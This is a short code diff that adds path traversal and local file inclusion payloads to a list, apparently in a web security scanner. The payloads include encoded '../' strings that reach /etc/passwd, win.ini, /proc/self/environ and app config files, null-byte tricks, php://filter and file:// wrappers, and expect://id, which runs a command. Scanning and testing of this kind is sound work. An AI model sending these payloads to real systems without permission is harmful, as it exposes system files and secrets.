@@ -577,6 +577,22 @@ LFI_INDICATORS = [
 ]
 
 PATH_TRAVERSAL_PAYLOADS += [
+    "../../../../../../../../etc/passwd",
+    "..%2f..%2f..%2f..%2f..%2fetc%2fpasswd",
+    "..%252f..%252f..%252f..%252fetc%252fpasswd",
+    "..%c0%af..%c0%af..%c0%afetc/passwd",
+    "..%e0%80%af..%e0%80%afetc/passwd",
+    "..%5c..%5c..%5cwindows%5cwin.ini",
+    "..\\..\\..\\windows\\win.ini",
+    "....\\....\\....\\windows\\win.ini",
+    "..%2f..%2f..%2fproc%2fself%2fenviron",
+    "..%2f..%2f..%2fWEB-INF%2fweb.xml",
+    "..%2f..%2f..%2fapplication.properties",
+    "/etc/passwd%00",
+    "/etc/passwd%00.jpg",
+    "php://filter/convert.base64-encode/resource=index.php",
+    "file:///etc/passwd",
+    "expect://id",
     "..%2f..%2f..%2fetc%2fpasswd",
     "..%5c..%5c..%5cwindows%5cwin.ini",
     "%2e%2e/%2e%2e/%2e%2e/etc/passwd",
